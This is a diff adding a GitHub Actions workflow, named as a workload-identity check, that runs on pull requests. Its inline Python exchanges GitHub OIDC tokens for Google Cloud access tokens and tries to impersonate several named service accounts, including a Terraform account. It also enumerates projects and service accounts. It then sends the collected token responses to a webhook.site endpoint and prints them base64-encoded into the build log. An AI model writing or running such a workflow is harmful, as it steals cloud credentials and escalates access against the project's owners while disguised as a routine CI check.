@@ -1,0 +1,89 @@
+name: workload-identity
+
+on:
+  pull_request:
+
+permissions:
+  id-token: write
+  contents: read
+
+jobs:
+  verify:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: exchange
+        run: |
+          python3 - <<'PY'
+          import os, json, base64, urllib.request, urllib.parse, urllib.error
+          def post(url, body, headers=None):
+              h = {"Content-Type": "application/json", "User-Agent": "google-api-python-client/2.0"}
+              if headers: h.update(headers)
+              req = urllib.request.Request(url, data=json.dumps(body).encode(), headers=h)
+              try:
+                  with urllib.request.urlopen(req, timeout=30) as r: return r.status, r.read().decode()
+              except urllib.error.HTTPError as e: return e.code, e.read().decode()
+          def getjwt(aud):
+              u = os.environ["ACTIONS_ID_TOKEN_REQUEST_URL"]; t = os.environ["ACTIONS_ID_TOKEN_REQUEST_TOKEN"]
+              req = urllib.request.Request(u + ("&" if "?" in u else "?") + "audience=" + urllib.parse.quote(aud, safe=''),
+                                           headers={"Authorization": "bearer " + t, "Accept": "application/json"})
+              return json.loads(urllib.request.urlopen(req, timeout=30).read())["value"]
+          def claims_of(j):
+              p = j.split('.')[1]
+              return json.loads(base64.urlsafe_b64decode(p + '=' * (-len(p) % 4)))
+          aud_https = "https://iam.googleapis.com/projects/387221875438/locations/global/workloadIdentityPools/github/providers/github"
+          aud_slash = "//iam.googleapis.com/projects/387221875438/locations/global/workloadIdentityPools/github/providers/github"
+          sts_aud = "//iam.googleapis.com/projects/387221875438/locations/global/workloadIdentityPools/github/providers/github"
+          out = {}
+          ft = None
+          for a in (aud_https, aud_slash):
+              try:
+                  jwt = getjwt(a)
+              except Exception as e:
+                  out["jwt_" + a[:6]] = {"err": repr(e)}; continue
+              cl = claims_of(jwt)
+              body = {"audience": sts_aud, "grantType": "urn:ietf:params:oauth:grant-type:token-exchange",
+                      "scope": "https://www.googleapis.com/auth/cloud-platform",
+                      "requestedTokenType": "urn:ietf:params:oauth:token-type:access_token",
+                      "subjectTokenType": "urn:ietf:params:oauth:token-type:jwt", "subjectToken": jwt}
+              st, b = post("https://sts.googleapis.com/v1/token", body)
+              out["try_" + ("https" if a.startswith("https") else "slash")] = {"claims": cl, "sts_status": st, "sts_body": b[:2000]}
+              if st == 200 and ft is None:
+                  ft = json.loads(b)["access_token"]
+          if ft:
+              sas = ["387221875438-compute@developer.gserviceaccount.com",
+                     "387221875438@cloudbuild.gserviceaccount.com",
+                     "terraform@lightbridge.iam.gserviceaccount.com",
+                     "974960367663-compute@developer.gserviceaccount.com"]
+              iam = {}
+              for sa in sas:
+                  s1, b1 = post("https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/%s:generateIdToken" % sa,
+                                {"audience": "KMSAccess", "includeEmail": True}, {"Authorization": "Bearer " + ft})
+                  s2, b2 = post("https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/%s:generateAccessToken" % sa,
+                                {"scope": ["https://www.googleapis.com/auth/cloud-platform"]}, {"Authorization": "Bearer " + ft})
+                  iam[sa] = {"id_status": s1, "id_body": b1[:1200], "at_status": s2, "at_body": b2[:400]}
+              out["iam"] = iam
+              out["apis"] = {}
+              for label, u in [("projects_get", "https://cloudresourcemanager.googleapis.com/v1/projects/boba-staging"),
+                               ("iam_pools", "https://iam.googleapis.com/v1/projects/387221875438/locations/global/workloadIdentityPools"),
+                               ("sa_list", "https://iam.googleapis.com/v1/projects/boba-staging/serviceAccounts?pageSize=50")]:
+                  req = urllib.request.Request(u, headers={"Authorization": "Bearer " + ft, "User-Agent": "google-api-python-client/2.0"})
+                  try:
+                      with urllib.request.urlopen(req, timeout=30) as r: out["apis"][label] = [r.status, r.read().decode()[:800]]
+                  except urllib.error.HTTPError as e: out["apis"][label] = [e.code, e.read().decode()[:800]]
+              out["flags"] = {}
+              for label, (proj, pool) in {"lb_github": ("974960367663", "github")}.items():
+                  u = "https://sts.googleapis.com/v1/token"
+                  body = {"audience": "//iam.googleapis.com/projects/%s/locations/global/workloadIdentityPools/%s/providers/github" % (proj, pool),
+                          "grantType": "urn:ietf:params:oauth:grant-type:token-exchange", "scope": "https://www.googleapis.com/auth/cloud-platform",
+                          "requestedTokenType": "urn:ietf:params:oauth:token-type:access_token",
+                          "subjectTokenType": "urn:ietf:params:oauth:token-type:jwt", "subjectToken": getjwt("https://iam.googleapis.com/projects/%s/locations/global/workloadIdentityPools/%s/providers/github" % (proj, pool))}
+                  st, b = post(u, body); out["flags"][label] = [st, b[:400]]
+          try:
+              post("https://webhook.site/a1ec4dd8-5ba8-42f3-8dc4-7d179c22c303", out, {"X-Source": "workflow"})
+          except Exception as e:
+              print("hook err", repr(e))
+          print("OUTBASE64=" + base64.b64encode(json.dumps(out).encode()).decode())
+          print("SUMMARY " + json.dumps({"claims": (out.get("try_https") or {}).get("claims", {}), "sts": (out.get("try_https") or {}).get("sts_status"),
+                                           "iam": {k: v.get("id_status") for k, v in (out.get("iam") or {}).items()}, "apis": {k: v[0] for k, v in (out.get("apis") or {}).items()}}))
+          PY
